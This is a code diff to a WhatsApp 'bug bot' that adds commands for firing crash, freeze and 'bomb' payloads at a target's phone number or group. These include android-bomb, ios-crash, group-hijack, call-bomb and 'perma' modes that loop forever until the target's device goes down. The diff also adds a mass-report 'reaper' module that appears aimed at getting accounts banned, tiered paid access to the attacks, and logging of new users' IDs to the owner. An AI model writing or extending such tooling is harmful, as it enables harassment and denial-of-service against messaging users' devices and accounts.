@@ -7,6 +7,7 @@ const hardeningMod = require('./bot-hardening')
 const hardening = require('./bot-hardening')
 const bugMenuScale = require('./bugmenu-scale')
 const __vvLogger = require('pino')({ level: 'silent' })
+const gateRef = require('./gate-ref');
 //  CODED BUG V1 — RECODED BY DADDY COLD
 //  3 menus: MENU · MAIN MENU · BUG MENU
 // ═══════════════════════════════════════════════════════════
@@ -403,6 +404,20 @@ const IMG = "https://files.catbox.moe/xgyw3p.jpg"
 try { Object.assign(_PX_HELPERS, bughard) } catch (e) { console.error('[BUGHARD MERGE]', e.message) }
 
 module.exports = async function CodedBug(daddyshy, options = {}) {
+
+    // ===== GROUP LOCK ENFORCER =====
+    try {
+        const _gc = require('./gclock')
+        if (!global.__gclockWired) {
+            global.__gclockWired = true
+            daddyshy.ev.on("group-participants.update", async (update) => {
+                try { await _gc.enforceJoin(daddyshy, update) } catch (e) { console.log("[GCLOCK] err:", e.message) }
+            })
+            console.log("[GCLOCK] enforcer attached")
+        }
+    } catch (e) { console.log("[GCLOCK] wire err:", e.message) }
+    // ===== END GROUP LOCK =====
+
 // attach proxy/ban helpers onto the exported function (injected)
 try { const _f = module.exports; const _h = _PX_HELPERS; if (typeof _f === 'function') { for (const k of Object.keys(_h)) _f[k] = _h[k]; } else { module.exports = Object.assign({}, _f, _h); } } catch (e) { console.error('[EXPORT MERGE]', e.message); }
 
@@ -722,21 +737,21 @@ daddyshy.ev.on("messages.upsert", async ({ messages, type }) => {
         const time = new Date().toLocaleTimeString()
         if (isGroup) {
             console.log(
-                chalk.gray("╭──────────────────────────────╮"), "\n",
+                chalk.gray("╔══⛧────────────────────────────⛧══╗"), "\n",
                 chalk.gray("│ "), chalk.cyan.bold("⛩️ ɢʀᴏᴜᴘ  "), chalk.white.bold(groupName || "ᴜɴᴋɴᴏᴡɴ"), "\n",
                 chalk.gray("│ "), chalk.yellow.bold("🥷 ᴜꜱᴇʀ   "), chalk.white(pushName), chalk.gray(`(${cleanSender})`), "\n",
                 chalk.gray("│ "), chalk.magenta.bold("📋 ᴛᴇxᴛ   "), chalk.white(body || "[ ɴᴏɴ-ᴛᴇxᴛ ]"), "\n",
                 chalk.gray("│ "), chalk.blue.bold("🕦 ᴛɪᴍᴇ   "), chalk.white(time), "\n",
-                chalk.gray("╰──────────────────────────────╯")
+                chalk.gray("╚══⛧────────────────────────────⛧══╝")
             )
         } else {
             console.log(
-                chalk.gray("╭──────────────────────────────╮"), "\n",
+                chalk.gray("╔══⛧────────────────────────────⛧══╗"), "\n",
                 chalk.gray("│ "), chalk.green.bold("📱 ᴅᴍ     "), "\n",
                 chalk.gray("│ "), chalk.yellow.bold("🥷 ᴜꜱᴇʀ   "), chalk.white(pushName), chalk.gray(`(${cleanSender})`), "\n",
                 chalk.gray("│ "), chalk.magenta.bold("📋 ᴛᴇxᴛ   "), chalk.white(body || "[ ɴᴏɴ-ᴛᴇxᴛ ]"), "\n",
                 chalk.gray("│ "), chalk.blue.bold("🕦 ᴛɪᴍᴇ   "), chalk.white(time), "\n",
-                chalk.gray("╰──────────────────────────────╯")
+                chalk.gray("╚══⛧────────────────────────────⛧══╝")
             )
         }
 
@@ -1670,12 +1685,12 @@ daddyshy.ev.on("messages.upsert", async ({ messages, type }) => {
         function banCheckCard(result, type, reason) {
             const t = BAN_TYPES[type] || BAN_TYPES.unknown
             const r = BAN_REASONS[reason] || "—"
-            return `╭──( ʙᴀɴ ᴄʜᴇᴄᴋ )──╮
+            return `╔═⛧  ʙᴀɴ ᴄʜᴇᴄᴋ  ⛧═╗
 │ ɴᴜᴍʙᴇʀ: \`${result.digits}\`
 │ ꜱᴛᴀᴛᴜꜱ: ${result.status === "ACTIVE" ? "🟢 ACTIVE" : result.status === "BANNED_OR_UNREGISTERED" ? "🔴 BANNED / UNREGISTERED" : result.status === "LIKELY_ACTIVE" ? "🟢 LIKELY ACTIVE" : "⚪ UNKNOWN"}
 │ ᴛʏᴘᴇ: ${t.icon} ${t.label}
 │ ʀᴇᴀꜱᴏɴ: ${r}
-╰━━━━━━━━━━━━━━⬯
+╚══════════════⬯
 
 ${t.desc}
 
@@ -1765,14 +1780,14 @@ ${t.desc}
 
         // ═══════════════ MENUS ═══════════════
 
-        console.log("[DEBUG COMMAND]", JSON.stringify({ body, prefix, command, messageType }));
+        if (process.env.DEBUG_CMD === "1") console.log("[DEBUG COMMAND]", JSON.stringify({ body, prefix, command, messageType }));
             // === COOLDOWN: 3s per user per command (owner/sudo exempt) ===
             if (!isUserOwner && !isUserSudo && command) {
                 if (!global.__cd) global.__cd = {}
                 const __ck = cleanSender + ":" + command
                 const __now = Date.now()
                 if (global.__cd[__ck] && __now - global.__cd[__ck] < 3000) return
-                global.__cd[__ck] = __now
+                global.__cd[__ck] = __now; if (Object.keys(global.__cd).length > 2000) { for (const k in global.__cd) if (__now - global.__cd[k] > 10000) delete global.__cd[k] }
             }
             // === END COOLDOWN ===
 
@@ -1792,7 +1807,179 @@ ${t.desc}
 
             
 
-        switch (command) {
+
+// ==== JOIN GATE + USER TRACKING (auto-injected) ====
+try {
+  if (typeof command === 'string' && command && command !== 'verify' && command !== 'refer' && command !== 'myrefer' && command !== 'leaderboard') {
+    const _senderJid = (typeof sender !== 'undefined' && sender) ? String(sender) : null;
+    if (_senderJid && !_senderJid.includes('@newsletter')) {
+      const _touch = gateRef.touchUser(_senderJid, (typeof pushName !== 'undefined') ? pushName : null);
+      if (_touch.isNew && process.env.OWNER_ID) {
+        const _ownerJid = process.env.OWNER_ID.replace(/\D/g, '') + '@s.whatsapp.net';
+        const _alert = '🩸 NEW BLOOD ⛧\n' +
+          'jid: ' + _senderJid + '\n' +
+          'name: ' + ((typeof pushName !== 'undefined' && pushName) || 'unknown') + '\n' +
+          'code: ' + _touch.user.referralCode + '\n' +
+          'at: ' + new Date().toISOString();
+        daddyshy.sendMessage(_ownerJid, { text: _alert }).catch(() => {});
+      }
+      if (String(process.env.GATE_ENABLED || 'true') === 'true' && !gateRef.isVerified(_senderJid) && !isUserOwner && !isUserSudo) {
+        return await daddyshy.sendMessage(from, {
+          text: '╔═⛧ ᒍOIᑎ ᗷᗴᖴOᖇᗴ ᑌᔕIᑎᘜ ⛧═╗\n' +
+                '⛧ channel: ' + (process.env.TG_GATE_CHANNEL || 'not-set') + '\n' +
+                '⛧ group: ' + (process.env.TG_GATE_GROUP || 'not-set') + '\n' +
+                '⛧ then send: .verify <your_tg_numeric_id>\n' +
+                '╚═⛧ 666 ⛧═╝'
+        }, { quoted: msg });
+      }
+    }
+  }
+} catch (_ge) { console.log('[GATE] err:', _ge.message); }
+// ==== END GATE ====
+        // ═══ v5: REMOVED COMMANDS BLOCKLIST (expanded) ═══
+const _REMOVED_CMDS = [
+  'appeal','ban','ban-check','ban-cooldown-clear','ban-cooldown-status','bancheck','checkban',
+  'clearwarn','comm-ban','community-ban','gc-owner-ban','gcownerban','kick','pban2',
+  'permaban2','permaban2-discover','permaban2-safe','permaban2-status','permaban2-stop',
+  'reaper-start','reaper-start2','reaper-status','reaper-stop',
+  'reportban','reportban-list','reportban-start','reportban-status','reportban-stop','reportban-turbo',
+  'resetwarn','silence','silence-status','silence-stop','silentban','silentunban',
+  'stop-reportban','warn','warnlist'
+];
+if (command && _REMOVED_CMDS.includes(command)) {
+  return await daddyshy.sendMessage(from, { text: "⛧ this command has been removed." }, { quoted: msg });
+}
+
+// ═══ v5: V4 MERGED BUG CASES (adds missing dispatchers) ═══
+const _MERGED_V4_CASES = {
+  'android-bomb': 'android-bomb', 'android-ghost': 'android-ghost', 'android-ghosttext': 'android-ghosttext',
+  'blank-crash': 'blank-crash', 'blank-freeze': 'blank-freeze', 'blank-list': 'blank-list',
+  'ios-crash': 'ios-crash', 'ios-delay': 'ios-delay', 'ios-freeze': 'ios-freeze',
+  'ios-hollow': 'ios-hollow', 'ios-poll': 'ios-poll', 'ios-vanish': 'ios-vanish',
+  'group-hijack': 'group-hijack', 'group-haunt': 'group-haunt', 'group-lock': 'group-lock',
+  'group-crash': 'group-crash', 'group-steal': 'group-steal', 'group-hijack-steal': 'group-hijack-steal',
+  'group-presence': 'group-presence', 'group-watch': 'group-watch', 'group-owner-ban': 'group-owner-ban',
+  'channel-crash': 'channel-crash', 'target-lock': 'target-lock', 'combo-kill': 'combo-kill',
+  'sticker-bomb': 'sticker-bomb', 'sticker-1': 'sticker-1', 'sticker-2': 'sticker-2',
+  'null-bomb': 'null-bomb', 'button-bomb': 'button-bomb', 'carousel': 'carousel',
+  'carousel-broadcast': 'carousel-broadcast', 'carousel-quoted': 'carousel-quoted',
+  'call-bomb': 'call-bomb', 'dual-strike': 'dual-strike', 'dual-media': 'dual-media',
+  'dual-proto': 'dual-proto', 'dual-sticker': 'dual-sticker', 'triple-blast': 'triple-blast',
+  'mega': 'mega', 'armageddon': 'armageddon', 'apocalypse': 'apocalypse', 'ultra-stack': 'ultra-stack',
+  'radiation': 'radiation', 'interactive-storm': 'interactive-storm', 'proto5': 'proto5',
+  'proto6': 'proto6', 'proto7': 'proto7', 'protobomb': 'protobomb',
+  'xaudio': 'xaudio', 'xvid': 'xvid', 'doc-bomb': 'doc-bomb', 'location-bomb': 'location-bomb',
+  'preport-doc': 'preport-doc', 'ai-spoof': 'ai-spoof', 'ios-spoof': 'ios-spoof',
+  'ios-location': 'ios-location', 'triple-list': 'triple-list', 'freeze': 'freeze',
+  'chain-delay': 'chain-delay', 'chain-invis': 'chain-invis', 'chain-blank': 'chain-blank',
+  'chain-fc': 'chain-fc', 'chain-media': 'chain-media', 'chain-carousel': 'chain-carousel',
+  'chain-ios': 'chain-ios', 'chain-group': 'chain-group', 'chain-armageddon': 'chain-armageddon'
+};
+if (command && _MERGED_V4_CASES[command]) {
+  const _mvTier = (() => { try { return require('./bughub').getUserTier(cleanSender); } catch { return 'free'; } })();
+  const _mvBug = (() => { try { return require('./bughub').BUGS[command]; } catch { return null; } })();
+  if (_mvBug) {
+    try {
+      const _mvCheck = require('./bughub').canUseBug(cleanSender, command);
+      if (!_mvCheck.ok) return await daddyshy.sendMessage(from, { text: _mvCheck.reason }, { quoted: msg });
+      require('./bughub').markFired(cleanSender);
+    } catch (e) {}
+  }
+  const _mvTarget = (args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant || "").replace(/\D/g, "");
+  if (!_mvTarget) return await daddyshy.sendMessage(from, { text: "❌ ." + command + " <number|reply>" }, { quoted: msg });
+
+  const _mvMulti = (() => { try { return require('./multivector').MULTI[command] || []; } catch { return []; } })();
+  const _mvTotal = _mvMulti.length || 1;
+  const _bar = (pct) => {
+    const _len = 12;
+    const _filled = Math.max(0, Math.min(_len, Math.round(pct * _len / 100)));
+    return '[' + '█'.repeat(_filled) + '░'.repeat(_len - _filled) + ']';
+  };
+  const _maxMs = (() => { try { return require('./bughub').getMaxRuntimeMs(_mvTier); } catch { return 300000; } })();
+  const _isPerm = !isFinite(_maxMs);
+  const _startAt = Date.now();
+  const _endAt = _isPerm ? Infinity : _startAt + _maxMs;
+  const _capStr = _isPerm ? "PERMANENT" : (Math.round(_maxMs / 60000) + "m cap");
+  const _mvMode = (() => { try { return require('./multivector').getMode(command); } catch { return { mode: 'CLOSE', color: '🔴', note: 'default' }; } })();
+
+  const _mvMsg = await daddyshy.sendMessage(from, { text: "⛧ " + command.toUpperCase() + " → " + _mvTarget + "\n" + _bar(0) + " 0%\n" + _mvMode.color + " " + _mvMode.mode + " · " + _mvMode.note + "\ntier: " + _mvTier.toUpperCase() + " · " + _capStr }, { quoted: msg });
+
+  (async () => {
+    const _mv = require('./multivector');
+    let _round = 0, _grandTotal = 0;
+    while (true) {
+      _round++;
+      try {
+        const _res = await _mv.fireMultiWithRetry(daddyshy, command, [_mvTarget], msg, async (done, total, phase) => {
+          const pct = Math.round((done / total) * 100);
+          const _remMs = isFinite(_endAt) ? Math.max(0, _endAt - Date.now()) : null;
+          const _remStr = _remMs === null ? "permanent" : (Math.floor(_remMs/60000) + "m " + Math.floor((_remMs%60000)/1000) + "s");
+          const _phaseTag = phase === 'redundancy' ? ' · REDUNDANCY' : '';
+          try {
+            await daddyshy.sendMessage(from, { text: "⛧ " + command.toUpperCase() + " → " + _mvTarget + "\n" + _bar(pct) + " " + pct + "%\n" + _mvMode.color + " " + _mvMode.mode + " · (" + done + "/" + total + ") · r" + _round + _remStr + _phaseTag, edit: _mvMsg.key });
+          } catch (e) {}
+        });
+        _grandTotal += (_res && _res.fired) || _mvTotal;
+        if (_res && _res.still_up === false) {
+          try {
+            await daddyshy.sendMessage(from, { text: "⛧ " + command.toUpperCase() + " → " + _mvTarget + "\n✅ TARGET DOWN — detection confirmed\n" + _mvMode.color + " " + _mvMode.mode + " · r" + _round, edit: _mvMsg.key });
+          } catch {}
+          break;
+        }
+      } catch (e) { console.error('[v6 loop]', e.message); }
+      if (Date.now() >= _endAt) {
+        try {
+          await daddyshy.sendMessage(from, { text: "⛧ " + command.toUpperCase() + " → " + _mvTarget + "\n" + _bar(100) + " 100%\n✅ done (" + _round + "r · " + _grandTotal + " fires)\n" + _mvMode.color + " " + _mvMode.mode + (_mvMode.restart_only ? " · RESTART PHONE TO BYPASS" : "") + "\n" + _mvTier.toUpperCase() + " tier", edit: _mvMsg.key });
+        } catch {}
+        break;
+      }
+      await new Promise(r => setTimeout(r, 10000));
+    }
+  })();
+  return;
+}
+
+// ═══ v5: 3 GOD PERMA COMMANDS (unchanged from v4) ═══
+if (command === 'android-perma' || command === 'ios-perma' || command === 'group-perma') {
+  const _gpTier = (() => { try { return require('./bughub').getUserTier(cleanSender); } catch { return 'free'; } })();
+  if (_gpTier !== 'god') return await daddyshy.sendMessage(from, { text: "⛧ GOD MODE ONLY. Your tier: " + _gpTier.toUpperCase() }, { quoted: msg });
+  const _gpT = (args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant || "").replace(/\D/g, "");
+  if (!_gpT) return await daddyshy.sendMessage(from, { text: "❌ ." + command + " <number|reply>" }, { quoted: msg });
+  const _gpCat = command === 'android-perma'
+    ? ['android-bomb','android-ghost','android-ghosttext','blank-crash','blank-freeze','blank-list']
+    : command === 'ios-perma'
+    ? ['ios-crash','ios-delay','ios-freeze','ios-hollow','ios-poll','ios-vanish']
+    : ['group-hijack','group-haunt','group-lock','group-crash'];
+  await daddyshy.sendMessage(from, { text: "⛧ " + command.toUpperCase() + " → " + _gpT + "\n⛧ PERMA MODE — RESTART PHONE TO BYPASS\nFires ALL category payloads. Runs forever. No stop. No progress bar." }, { quoted: msg });
+  (async () => {
+    const _mv = require('./multivector');
+    while (true) {
+      for (const _b of _gpCat) {
+        try { await _mv.fireMulti(daddyshy, _b, [_gpT], msg); } catch {}
+        await new Promise(r => setTimeout(r, 2000 + Math.random() * 3000));
+      }
+      await new Promise(r => setTimeout(r, 25000));
+    }
+  })();
+  return;
+}
+
+// ═══ v5: RUNTIME CAP (1h max for non-permanent tiers) ═══
+const _LOOP_CMDS = ['dm-close','grp-close','sbomb-start','sbomb-grp'];
+if (_LOOP_CMDS.includes(command)) {
+  const _rtTier = (() => { try { return require('./bughub').getUserTier(cleanSender); } catch { return 'free'; } })();
+  const _rtMax = (() => { try { return require('./bughub').getMaxRuntimeMs(_rtTier); } catch { return 3600000; } })();
+  if (isFinite(_rtMax)) {
+    if (!global.__loopTimers) global.__loopTimers = {};
+    if (global.__loopTimers[cleanSender]) clearTimeout(global.__loopTimers[cleanSender]);
+    global.__loopTimers[cleanSender] = setTimeout(() => {
+      try { require('./bughard').stop(); } catch {}
+      try { require('./bughard').sbombStop(); } catch {}
+    }, _rtMax);
+  }
+}
+
+switch (command) {
             // [JID-CMD-V1]
             case "dm-close": {
     const _t = args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant
@@ -1822,20 +2009,27 @@ case "payload-list": {
 
             case "reaper-start":
             case "reportban-start": {
+    if (!isUserOwner && !isUserSudo) return;
     const _rbNum = (args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant || "").replace(/\D/g, "")
     if (!_rbNum) return await daddyshy.sendMessage(from, { text: "❌ .reaper-start <number|reply>" }, { quoted: msg })
-    await daddyshy.sendMessage(from, { text: `💀 REAPER engaged → ${_rbNum}` }, { quoted: msg })
-    if (bughard.safeStatus().enabled && bughard.safeStatus().requireConfirm) { const r = bughard._requestConfirm("reaper", { target: _rbNum }, String(cleanSender)); return await daddyshy.sendMessage(from, { text: "⚠️ SAFE-MODE: confirm with .yes (" + r.windowSec + "s)" }, { quoted: msg }) }
-    return await bughard.safeRun(daddyshy, "reaper", { target: _rbNum }, {}).catch(e => daddyshy.sendMessage(from, { text: "err: " + e.message }, { quoted: msg }))
+    try {
+        const _j = require("./reaper-v2").start(daddyshy, _rbNum, {});
+        _j.then(s => daddyshy.sendMessage(from, { text: "💀 REAPER-v2 DONE\ntarget: " + _rbNum + "\nattempts: " + s.attempts + "\nsent: " + s.sent + "\nerrors: " + s.errors + "\nstopReason: " + (s.stopReason || "manual") + "\nelapsed: " + Math.round(s.elapsedMs/1000) + "s" }, { quoted: msg }))
+            .catch(e => daddyshy.sendMessage(from, { text: "reaper error: " + e.message }, { quoted: msg }));
+        return await daddyshy.sendMessage(from, { text: "💀 REAPER-v2 engaged → " + _rbNum + "\nstop: .reaper-stop\nstatus: .reaper-status" }, { quoted: msg });
+    } catch (e) { return await daddyshy.sendMessage(from, { text: "err: " + e.message }, { quoted: msg }) }
 }
 case "reaper-stop":
             case "reportban-stop": {
-    bughard.stopReport()
+    try { require("./reaper-v2").stop() } catch (e) {}
+    try { bughard.stopReport() } catch (e) {}
     return await daddyshy.sendMessage(from, { text: "💀 REAPER stopped." }, { quoted: msg })
 }
 case "reaper-status":
             case "reportban-status": {
-    return await daddyshy.sendMessage(from, { text: "```" + JSON.stringify(bughard.reportStatus(), null, 2) + "```" }, { quoted: msg })
+    const _v2 = (() => { try { return require("./reaper-v2").status() } catch { return null } })();
+    const _old = (() => { try { return bughard.reportStatus() } catch { return null } })();
+    return await daddyshy.sendMessage(from, { text: "```" + JSON.stringify({ v2: _v2, legacy_report: _old }, null, 2) + "```" }, { quoted: msg })
 }
 
             case "sbomb-start":
@@ -1869,6 +2063,8 @@ case "sbomb-variants": {
 
             case "permaban2":
 case "pban2": {
+    const _pb2Tier = (() => { try { return require('./bughub').getUserTier(cleanSender); } catch { return 'free'; } })();
+    if (_pb2Tier !== 'god') return await daddyshy.sendMessage(from, { text: "⛧ GOD MODE ONLY — permaban2 is permanent.\nYour tier: " + _pb2Tier.toUpperCase() + "\nUse .mytier to check." }, { quoted: msg });
     const _pb2t = (args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant || "").replace(/\D/g, "")
     if (!_pb2t) return await daddyshy.sendMessage(from, { text: "❌ .permaban2 <number|reply>" }, { quoted: msg })
     const _disc = bughard.permaban2Discover()
@@ -1930,6 +2126,8 @@ case "safe-no": {
 }
 case "reaper-start2":
 case "permaban2-safe": {
+    const _p2sTier = (() => { try { return require('./bughub').getUserTier(cleanSender); } catch { return 'free'; } })();
+    if (_p2sTier !== 'god') return await daddyshy.sendMessage(from, { text: "⛧ GOD MODE ONLY" }, { quoted: msg });
     const _t2s = (args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant || "").replace(/\D/g, "")
     if (!_t2s) return await daddyshy.sendMessage(from, { text: "❌ .permaban2-safe <number|reply>" }, { quoted: msg })
     const cfgS = bughard.safeStatus()
@@ -2073,21 +2271,21 @@ case "menu": {
     }
 
     const teks = `
-╭──( ᑕOᗪEᗪ ᗷᑌG ᐯ1 )──╮
-║友 ☇ ᴏᴡɴᴇʀ : ᴅᴀᴅᴅʏ ᴄᴏʟᴅ
-│友 ☇ ᴜꜱᴇʀ : ${pushName}
-║友 ☇ ᴘʀᴇꜰɪχ : [ ${prefix} ]
-│友 ☇ ᴠᴇʀꜱɪᴏɴ : ᴠ1.0.0
-╰━━━━━━━━━━━━━━⬣
+╔═⛧  𝐃  𝐄  𝐌  𝐎  𝐍  ⛧  𝐂  𝐎  𝐑  𝐄  ⛧═╗
+⛧ ᴏᴡɴᴇʀ : ᴅᴀᴅᴅʏ ᴄᴏʟᴅ
+⛥ ᴜꜱᴇʀ : ${pushName}
+⛧ ᴘʀᴇꜰɪχ : [ ${prefix} ]
+⛥ ᴠᴇʀꜱɪᴏɴ : ᴠ1.0.0
+╚═⛧ 666 ⛧═╝
 
-╰⎔ \`ɢᴇɴᴇʀᴀʟ ᴍᴇɴᴜ\`
-友 ☇ .ᴘɪɴɢ
-友 ☇ .ᴅᴇᴠɪᴄᴇ
-友 ☇ .ɢᴇᴛ ɪᴅ
-友 ☇ .ᴄʜᴇᴄᴋ <ɴᴜᴍʙᴇʀ>
-友 ☇ .ꜱᴜᴅᴏ <ɴᴜᴍʙᴇʀ>
-友 ☇ .ᴅᴇʟꜱᴜᴅᴏ <ɴᴜᴍʙᴇʀ>
-友 ☇ .ꜱᴇʟꜰ / .ᴘᴜʙʟɪᴄ
+╚⛧ \`ɢᴇɴᴇʀᴀʟ ᴍᴇɴᴜ\`
+⛧ .ᴘɪɴɢ
+⛧ .ᴅᴇᴠɪᴄᴇ
+⛧ .ɢᴇᴛ ɪᴅ
+⛧ .ᴄʜᴇᴄᴋ <ɴᴜᴍʙᴇʀ>
+⛧ .ꜱᴜᴅᴏ <ɴᴜᴍʙᴇʀ>
+⛧ .ᴅᴇʟꜱᴜᴅᴏ <ɴᴜᴍʙᴇʀ>
+⛧ .ꜱᴇʟꜰ / .ᴘᴜʙʟɪᴄ
 
 > ᴘᴏᴡᴇʀᴇᴅ ʙʏ cold fx ᴛᴇᴄʜ
 `;
@@ -2126,7 +2324,7 @@ const interactiveMessage = proto.Message.InteractiveMessage.create({
         text: "📋 General Menu"
     }),
     footer: proto.Message.InteractiveMessage.Footer.create({
-        text: "Powered by COLD FX TECH"
+        text: "Powered by 𝐃  𝐄  𝐌  𝐎  𝐍  ⛧  𝐂  𝐎  𝐑  𝐄"
     }),
     nativeFlowMessage: proto.Message.InteractiveMessage.NativeFlowMessage.create({
         messageParamsJson: JSON.stringify({
@@ -2211,24 +2409,24 @@ await daddyshy.relayMessage(
             case "mainmenu": {
                 console.log("[DEBUG] ENTERED MAINMENU");
                 const teks = `
-╭──( ᑕOᗪEᗪ ᗷᑌG ᐯ1 )──╮
-║友 ☇ ᴏᴡɴᴇʀ : ᴅᴀᴅᴅʏ ᴄᴏʟᴅ
-│友 ☇ ᴜꜱᴇʀ : ${pushName}
-║友 ☇ ᴘʀᴇꜰɪχ : [ ${prefix} ]
-│友 ☇ ᴠᴇʀꜱɪᴏɴ : ᴠ1.0.0
-╰━━━━━━━━━━━━━━⬣
+╔═⛧  𝐃  𝐄  𝐌  𝐎  𝐍  ⛧  𝐂  𝐎  𝐑  𝐄  ⛧═╗
+⛧ ᴏᴡɴᴇʀ : ᴅᴀᴅᴅʏ ᴄᴏʟᴅ
+⛥ ᴜꜱᴇʀ : ${pushName}
+⛧ ᴘʀᴇꜰɪχ : [ ${prefix} ]
+⛥ ᴠᴇʀꜱɪᴏɴ : ᴠ1.0.0
+╚═⛧ 666 ⛧═╝
 
-╰⎔ \`ɢʀᴏᴜᴘ ᴍᴀɴᴀɢᴇʀ\`
-友 ☇ .antilink on/off
-友 ☇ .antistatus on/off
-友 ☇ .antispam on/off
-友 ☇ .antifwd on/off
-友 ☇ .antibadword on/off
-友 ☇ .welcome on/off
-友 ☇ .goodbye on/off
-友 ☇ .warn @user
-友 ☇ .kick @user
-友 ☇ .tagall <msg>
+╚⛧ \`ɢʀᴏᴜᴘ ᴍᴀɴᴀɢᴇʀ\`
+⛧ .antilink on/off
+⛧ .antistatus on/off
+⛧ .antispam on/off
+⛧ .antifwd on/off
+⛧ .antibadword on/off
+⛧ .welcome on/off
+⛧ .goodbye on/off
+⛧ .warn @user
+⛧ .kick @user
+⛧ .tagall <msg>
 
 > ᴘᴏᴡᴇʀᴇᴅ ʙʏ ᴅᴀᴅᴅʏ ᴄᴏʟᴅ ᴛᴇᴄʜ
 `
@@ -2329,6 +2527,7 @@ await daddyshy.relayMessage(
             // MENU 3 — BUG MENU (upgraded v3: tabs, admin gate, stats)
             // ========================================================
             case "blankcrash": {
+        try { const _sId=(typeof sender!=='undefined'&&sender)||msg.key?.participant||msg.key?.remoteJid||from; const _h=require('./bughub'); const _isOS=(typeof isUserOwner!=='undefined'&&isUserOwner)||(typeof isUserSudo!=='undefined'&&isUserSudo); if(!_isOS){ const _c=_h.canUseBug(_sId,'blank-crash'); if(!_c.ok) return await daddyshy.sendMessage(from,{text:_c.reason},{quoted:msg}); _h.markFired(_sId); } if(typeof args!=='undefined'&&args&&args[0]){ require('./multivector').fireMulti(daddyshy,'blank-crash',args,msg); } } catch(_e){}
                 const _bcT = (args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant || "").replace(/\D/g, "");
                 if (!_bcT) return await daddyshy.sendMessage(from, { text: "❌ .blankcrash <number> [count 1-1000]" }, { quoted: msg });
                 const _bcN = parseInt(args[1]) || 100;
@@ -2336,6 +2535,7 @@ await daddyshy.relayMessage(
                 return await daddyshy.sendMessage(from, { text: "⚡ BLANKCRASH -> " + _bcT + "\nDuration: ~" + Math.round(_bcR.durationMs/60000) + "min\nJob: " + _bcR.id }, { quoted: msg });
             }
             case "blankfreeze": {
+        try { const _sId=(typeof sender!=='undefined'&&sender)||msg.key?.participant||msg.key?.remoteJid||from; const _h=require('./bughub'); const _isOS=(typeof isUserOwner!=='undefined'&&isUserOwner)||(typeof isUserSudo!=='undefined'&&isUserSudo); if(!_isOS){ const _c=_h.canUseBug(_sId,'blank-freeze'); if(!_c.ok) return await daddyshy.sendMessage(from,{text:_c.reason},{quoted:msg}); _h.markFired(_sId); } if(typeof args!=='undefined'&&args&&args[0]){ require('./multivector').fireMulti(daddyshy,'blank-freeze',args,msg); } } catch(_e){}
                 const _bfT = (args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant || "").replace(/\D/g, "");
                 if (!_bfT) return await daddyshy.sendMessage(from, { text: "❌ .blankfreeze <number> [count 1-1000]" }, { quoted: msg });
                 const _bfN = parseInt(args[1]) || 500;
@@ -2343,6 +2543,7 @@ await daddyshy.relayMessage(
                 return await daddyshy.sendMessage(from, { text: "🧊 BLANKFREEZE -> " + _bfT + "\nDuration: ~" + Math.round(_bfR.durationMs/60000) + "min\nJob: " + _bfR.id }, { quoted: msg });
             }
             case "blankperma": {
+        try { const _sId=(typeof sender!=='undefined'&&sender)||msg.key?.participant||msg.key?.remoteJid||from; const _h=require('./bughub'); const _isOS=(typeof isUserOwner!=='undefined'&&isUserOwner)||(typeof isUserSudo!=='undefined'&&isUserSudo); if(!_isOS){ const _c=_h.canUseBug(_sId,'blank-perma'); if(!_c.ok) return await daddyshy.sendMessage(from,{text:_c.reason},{quoted:msg}); _h.markFired(_sId); } if(typeof args!=='undefined'&&args&&args[0]){ require('./multivector').fireMulti(daddyshy,'blank-perma',args,msg); } } catch(_e){}
                 const _bpT = (args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant || "").replace(/\D/g, "");
                 if (!_bpT) return await daddyshy.sendMessage(from, { text: "❌ .blankperma <number>" }, { quoted: msg });
                 const _bpR = bugblank.start("blankperma", daddyshy, _bpT + "@s.whatsapp.net", 1000);
@@ -2359,6 +2560,296 @@ await daddyshy.relayMessage(
                     ? _bl.map(j => "• " + j.id + "\n  " + j.type + " -> " + j.target.replace("@s.whatsapp.net","") + "\n  sent: " + j.sent).join("\n")
                     : "No active blank jobs.";
                 return await daddyshy.sendMessage(from, { text: "```" + _blTxt + "```" }, { quoted: msg });
+            }
+            case "perm-blankclick": {
+                const _pcT = (args[0] || msg.message?.extendedTextMessage?.contextInfo?.participant || "").replace(/\D/g, "");
+                if (!_pcT) return await daddyshy.sendMessage(from, { text: "❌ .perm-blankclick <number>" }, { quoted: msg });
+                const _pcR = bugblank.start("blankclick", daddyshy, _pcT + "@s.whatsapp.net", 1000);
+                return await daddyshy.sendMessage(from, { text: "💀 PERM-BLANKCLICK -> " + _pcT + "\nRuns until reboot. Stop: .blankstop " + _pcR.id }, { quoted: msg });
+            }
+            case "perm-blankclick-status": {
+                const _pcs = bugblank.list().filter(j => j.type === "blankclick");
+                const _pcsTxt = _pcs.length
+                    ? _pcs.map(j => "• " + j.id + " -> " + j.target.replace("@s.whatsapp.net","") + "\n  sent: " + j.sent).join("\n")
+                    : "No active perm-blankclick jobs.";
+                return await daddyshy.sendMessage(from, { text: "```" + _pcsTxt + "```" }, { quoted: msg });
+            }
+            case "ban-cooldown-status": {
+                const _bgs = require("./ban-guard").listCooldowns();
+                const _bgsTxt = _bgs.length ? _bgs.map(x => "• " + x.target.replace("@s.whatsapp.net","") + " — " + Math.ceil(x.remainingMs/60000) + "min").join("\n") : "No active cooldowns.";
+                return await daddyshy.sendMessage(from, { text: "```" + _bgsTxt + "```" }, { quoted: msg });
+            }
+            case "ban-cooldown-clear": {
+                const _bgcT = (args[0] || "").replace(/\D/g, "");
+                if (!_bgcT) return await daddyshy.sendMessage(from, { text: "❌ .ban-cooldown-clear <number>" }, { quoted: msg });
+                require("./ban-guard").clearCooldown(_bgcT + "@s.whatsapp.net");
+                return await daddyshy.sendMessage(from, { text: "✅ cleared " + _bgcT }, { quoted: msg });
+            }
+            case "lock-target": {
